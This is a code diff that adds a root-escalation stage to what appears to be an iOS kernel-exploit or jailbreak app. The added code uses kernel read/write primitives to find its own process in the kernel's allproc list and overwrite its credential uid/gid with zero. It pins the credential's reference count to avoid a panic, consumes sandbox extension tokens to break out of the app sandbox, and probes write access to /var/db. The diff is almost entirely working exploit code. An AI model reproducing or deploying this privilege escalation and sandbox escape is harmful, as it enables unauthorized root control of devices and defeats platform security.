@@ -3,6 +3,200 @@
 #import <UIKit/UIKit.h>
 #import <sys/sysctl.h>
 
+// ---------------------------------------------------------------------------
+// Root: patch this process's credential to uid/gid 0 and lift the sandbox.
+
+#import "sandbox_token.h"
+#import <errno.h>
+#import <fcntl.h>
+#import <dirent.h>
+#import <string.h>
+#import <unistd.h>
+
+extern int64_t sandbox_extension_consume(const char *token);
+
+static uint64_t RootStripPointer(uint64_t pointer)
+{
+    register uint64_t address __asm__("x0") = pointer;
+    __asm__(".long 0xdac147e0" : "+r"(address)); // XPACD
+    return address;
+}
+
+static BOOL RootRead(uint64_t address, void *out, size_t size)
+{
+    return krw_kreadbuf(address, out, size) == KRWStatusOK;
+}
+
+static BOOL RootReadPointer(uint64_t address, uint64_t *out)
+{
+    uint64_t raw = 0;
+    if (!RootRead(address, &raw, sizeof raw)) return NO;
+    *out = RootStripPointer(raw);
+    return YES;
+}
+
+static BOOL RootWrite64(uint64_t address, uint64_t value)
+{
+    return krw_kwrite64_exact(address, value) == KRWStatusOK;
+}
+
+static NSString *RootHex(uint64_t value)
+{
+    return [NSString stringWithFormat:@"0x%016llx", value];
+}
+
+static NSArray<NSString *> *ApplyRootCredentials(void)
+{
+    NSMutableArray<NSString *> *out = [NSMutableArray array];
+    KRWProcessLayout layout = {0};
+    if (!krw_process_layout(&layout)) {
+        [out addObject:@"ROOT FAIL: patchfinder has no process layout"];
+        return out;
+    }
+    uint64_t slide = krw_info().kernelSlide;
+    [out addObject:[NSString stringWithFormat:
+        @"ROOT layout allproc=%@ pidOff=0x%x procROOff=0x%x procROCredOff=0x%x "
+        @"credLabelOff=0x%x labelSandboxOff=0x%x",
+        RootHex(layout.allproc + slide), layout.procPidOffset,
+        layout.procROOffset, layout.procROCredOffset,
+        layout.credLabelOffset, layout.labelSandboxOffset]];
+
+    uint64_t proc = 0;
+    if (!RootReadPointer(layout.allproc + slide, &proc) || !proc) {
+        [out addObject:@"ROOT FAIL: allproc head unreadable"];
+        return out;
+    }
+    int32_t self = getpid();
+    uint64_t selfProc = 0;
+    unsigned i = 0;
+    for (; proc && i < 8192; i++) {
+        int32_t pid = -1;
+        if (!RootRead(proc + layout.procPidOffset, &pid, sizeof pid)) break;
+        if (pid == self) { selfProc = proc; break; }
+        uint64_t next = 0;
+        if (!RootReadPointer(proc, &next)) break;
+        proc = next;
+    }
+    if (!selfProc) {
+        [out addObject:[NSString stringWithFormat:
+            @"ROOT FAIL: pid %d not on allproc", self]];
+        return out;
+    }
+    [out addObject:[NSString stringWithFormat:
+        @"ROOT proc=%@ pid=%d (allproc entry %u)",
+        RootHex(selfProc), self, i]];
+
+    uint64_t ro = 0, cred = 0;
+    if (!RootReadPointer(selfProc + layout.procROOffset, &ro) || !ro ||
+        !RootReadPointer(ro + layout.procROCredOffset, &cred) || !cred) {
+        [out addObject:@"ROOT FAIL: proc_ro/cred unreadable"];
+        return out;
+    }
+    [out addObject:[NSString stringWithFormat:@"ROOT cred=%@", RootHex(cred)]];
+
+    uint8_t dump[0x100] = {0};
+    if (!RootRead(cred, dump, sizeof dump)) {
+        [out addObject:@"ROOT FAIL: cred dump failed"];
+        return out;
+    }
+    NSMutableString *d = [NSMutableString stringWithString:@"ROOT cred dump:"];
+    for (int k = 0; k < 16; k++) {
+        uint64_t q = 0;
+        memcpy(&q, dump + k * 8, 8);
+        [d appendFormat:@" %llx", q];
+    }
+    [out addObject:d];
+
+    uint32_t me = getuid();
+    int posix = -1;
+    for (int off = 0; off + 96 <= (int)sizeof dump; off += 4) {
+        uint32_t u[3];
+        memcpy(u, dump + off, sizeof u);
+        uint16_t ng = 0;
+        memcpy(&ng, dump + off + 12, sizeof ng);
+        if (u[0] == me && u[1] == me && u[2] == me && ng >= 1 && ng <= 16) {
+            posix = off;
+            break;
+        }
+    }
+    if (posix < 0) {
+        [out addObject:[NSString stringWithFormat:
+            @"ROOT FAIL: no uid triple %u in cred dump", me]];
+        return out;
+    }
+    uint32_t rgid = 0, sgid = 0, gmuid = 0, flags = 0;
+    memcpy(&rgid, dump + posix + 80, 4);
+    memcpy(&sgid, dump + posix + 84, 4);
+    memcpy(&gmuid, dump + posix + 88, 4);
+    memcpy(&flags, dump + posix + 92, 4);
+    [out addObject:[NSString stringWithFormat:
+        @"ROOT posix=cred+0x%x uid=%u ruid=%u svuid=%u rgid=%u svgid=%u gmuid=%u flags=0x%x",
+        posix, me, me, me, rgid, sgid, gmuid, flags]];
+
+    uint64_t at = cred + (uint64_t)posix;
+    BOOL ok = YES;
+    ok = RootWrite64(at, 0) && ok;                                 // uid, ruid
+    uint64_t q8 = 0;
+    RootRead(at + 8, &q8, 8);
+    ok = RootWrite64(at + 8, q8 & 0xffffffff00000000ULL) && ok;    // svuid, keep ngroups
+    ok = RootWrite64(at + 80, 0) && ok;                            // rgid, svgid
+    uint64_t q88 = 0;
+    RootRead(at + 88, &q88, 8);
+    ok = RootWrite64(at + 88, q88 & 0xffffffff00000000ULL) && ok;  // gmuid = 0, keep flags
+
+    // The SMR cred hash is computed from content: a mutated cred must never
+    // be unlinked (smr_shash_remove panics when the bucket does not match).
+    // Bump cr_ref so this cred is never retired.
+    if (posix >= 0x10) {
+        uint64_t ref = 0;
+        if (RootRead(cred + (uint64_t)posix - 8, &ref, 8)) {
+            [out addObject:[NSString stringWithFormat:
+                @"ROOT cr_ref=%@ -> %@ (kept alive)",
+                RootHex(ref), RootHex(ref + 0x1000)]];
+            RootWrite64(cred + (uint64_t)posix - 8, ref + 0x1000);
+        }
+    }
+    [out addObject:[NSString stringWithFormat:
+        @"ROOT writes=%s uid=%u euid=%u gid=%u egid=%u",
+        ok ? "ok" : "PARTIAL", getuid(), geteuid(), getgid(), getegid()]];
+
+    NSString *failure = nil;
+    NSDictionary<NSString *, NSString *> *tokens = krw_sandbox_issue_tokens(
+        @[@"/", @"/private/var"], NULL, &failure);
+    if (!tokens.count) {
+        [out addObject:[NSString stringWithFormat:@"ROOT sandbox tokens: none (%@)",
+            failure ?: @"unknown"]];
+    } else {
+        for (NSString *path in tokens) {
+            int64_t handle = sandbox_extension_consume(tokens[path].UTF8String);
+            [out addObject:[NSString stringWithFormat:@"ROOT sandbox %@ handle=%lld",
+                path, handle]];
+        }
+    }
+
+    errno = 0;
+    int fd = open("/var/db/.terminus_root_probe", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    int e1 = errno;
+    if (fd >= 0) {
+        (void)write(fd, "root\n", 5);
+        close(fd);
+        unlink("/var/db/.terminus_root_probe");
+    }
+    [out addObject:[NSString stringWithFormat:
+        @"ROOT write /var/db -> fd=%d errno=%d (%s)", fd, e1, strerror(e1)]];
+
+    errno = 0;
+    DIR *dir = opendir("/var/db");
+    int e2 = errno;
+    int n = 0;
+    if (dir) { while (readdir(dir)) n++; closedir(dir); }
+    [out addObject:[NSString stringWithFormat:
+        @"ROOT opendir /var/db -> %s entries=%d errno=%d (%s)",
+        dir ? "ok" : "fail", n, e2, strerror(e2)]];
+    return out;
+}
+
+
 static NSString *SystemValue(const char *name)
 {
     size_t size = 0;
@@ -245,6 +439,8 @@ static NSString *SystemValue(const char *name)
         [self append:[NSString stringWithFormat:
             @"Kernel base: %#llx\nKernel slide: %#llx\nCapabilities: %#llx",
             info.kernelBase, info.kernelSlide, info.capabilities]];
+        [self appendStage:@"3/3  root"];
+        for (NSString *line in ApplyRootCredentials()) [self append:line];
         [self finish:KRWStatusOK];
     });
 }
